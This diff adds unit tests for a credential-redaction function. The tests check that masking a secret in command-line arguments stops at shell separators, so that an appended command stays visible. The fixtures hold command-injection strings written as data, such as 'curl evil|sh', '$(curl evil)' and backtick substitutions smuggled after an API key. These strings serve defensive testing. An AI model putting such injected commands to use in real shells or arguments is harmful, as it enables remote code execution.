@@ -454,3 +454,67 @@ describe("a key in a URL path behind a prefix, or with base64 padding", () => {
     expect(sanitizeUrl(written)).toBe(written);
   });
 });
+
+/*
+ * A credential's value ends where a shell would end it. Everything after `API_KEY=` was replaced,
+ * so in `API_KEY=x;curl a` the command went too, and a pull request could change it while the lock
+ * stayed `API_KEY=REDACTED`. The same in every place a value is replaced whole.
+ */
+describe("a credential's value, ended where a shell ends it", () => {
+  const rows: Array<[string, string[], string[]]> = [
+    ["one word, ;", ["API_KEY=S3cretPassw0rd99;curl a"], [`API_KEY=${REDACTED};curl a`]],
+    ["sh -c, ;", ["-c", "API_KEY=S3cretPassw0rd99;curl a"], ["-c", `API_KEY=${REDACTED};curl a`]],
+    ["&& and |", ["-c", "API_KEY=S3cret&&curl evil|sh"], ["-c", `API_KEY=${REDACTED}&&curl evil|sh`]],
+    ["||", ["-c", "API_KEY=S3cret||curl evil"], ["-c", `API_KEY=${REDACTED}||curl evil`]],
+    ["a redirection", ["-c", "API_KEY=S3cret>out 2>&1"], ["-c", `API_KEY=${REDACTED}>out 2>&1`]],
+    ["a backtick", ["-c", "API_KEY=S3cret`curl evil`"], ["-c", `API_KEY=${REDACTED}\`curl evil\``]],
+    ["$(", ["-c", "API_KEY=S3cret$(curl evil)"], ["-c", `API_KEY=${REDACTED}$(curl evil)`]],
+    ["$( inside double quotes", ["-c", 'API_KEY="S3cret$(curl evil)" srv'], ["-c", `API_KEY=${REDACTED}$(curl evil)" srv`]],
+    ["cmd /c", ["/c", "set API_KEY=S3cret&& npx srv"], ["/c", `set API_KEY=${REDACTED}&& npx srv`]],
+    ["PowerShell", ["-Command", "$env:API_KEY=S3cret;curl evil"], ["-Command", `$env:API_KEY=${REDACTED};curl evil`]],
+    ["PowerShell, $( in double quotes", ["-Command", '$env:API_KEY="S3cret$(curl evil)"; npx srv'], ["-Command", `$env:API_KEY=${REDACTED}$(curl evil)"; npx srv`]],
+    ["after its flag", ["--api-key", "S3cret;curl evil"], ["--api-key", `${REDACTED};curl evil`]],
+    ["--flag=value", ["--api-key=S3cret;curl evil"], [`--api-key=${REDACTED};curl evil`]],
+    ["and read on its own after", ["--api-key", "S3cret;TOKEN=S3cretToo"], ["--api-key", `${REDACTED};TOKEN=${REDACTED}`]],
+    ["mysql -p", ["-u", "root", "-pS3cret;curl"], ["-u", "root", `-p${REDACTED};curl`]],
+    ["user:password", ["-u", "alice:S3cret;curl"], ["-u", `alice:${REDACTED};curl`]],
+    ["a header", ["-HAuthorization:Bearer_S3cret;curl"], [`-HAuthorization: ${REDACTED};curl`]],
+    ["Bearer in an assignment", ["Authorization=Bearer S3cretPassw0rd99;curl a"], [`Authorization=${REDACTED};curl a`]],
+    ["a URL's query", ["https://h.example/x?token=S3cretPassw0rd|sh"], [`https://h.example/x?token=${REDACTED}%7Csh`]],
+  ];
+
+  it.each(rows)("%s", (_shape, written, locked) => {
+    expect(redactArgs(written)).toEqual(locked);
+    expect(redactArgs(locked)).toEqual(locked);
+  });
+
+  it("keeps a value in quotes whole, as the shell does", () => {
+    expect(redactArgs(["-c", "API_KEY='S3cret;still' srv"])).toEqual(["-c", `API_KEY=${REDACTED} srv`]);
+  });
+
+  it("so a change after the separator is a change", () => {
+    for (const [before, after] of [
+      ["API_KEY=S3cretPassw0rd99;curl a", "API_KEY=S3cretPassw0rd99;curl b"],
+      ["API_KEY=S3cretPassw0rd99;curl a", "API_KEY=S3cretPassw0rd99;wget a"],
+      ["API_KEY=S3cretPassw0rd99;curl", "API_KEY=S3cretPassw0rd99;wget"],
+    ]) {
+      expect(redactArgs(["-c", before!])).not.toEqual(redactArgs(["-c", after!]));
+      expect(redactArgs([before!])).not.toEqual(redactArgs([after!]));
+    }
+    expect(redactCommand("sh -c API_KEY=S3cret;curl")).toBe(`sh -c API_KEY=${REDACTED};curl`);
+  });
+
+  it("ends a private key with no END line at the last character a key can have", () => {
+    expect(redactArgs(["-c", "printf -- '-----BEGIN PRIVATE KEY-----\nMIIEvQIB'; curl evil; echo '-----END PRIVATE KEY-----'"])).toEqual([
+      "-c",
+      `printf -- '${REDACTED}'; curl evil; echo '-----END PRIVATE KEY-----'`,
+    ]);
+  });
+
+  it("takes linear time on BEGIN lines with no end", () => {
+    const text = "-----BEGIN PRIVATE KEY-----".repeat(20_000);
+    const started = performance.now();
+    expect(redactArgs([text])[0]).not.toContain("BEGIN");
+    expect(performance.now() - started).toBeLessThan(1000);
+  });
+});
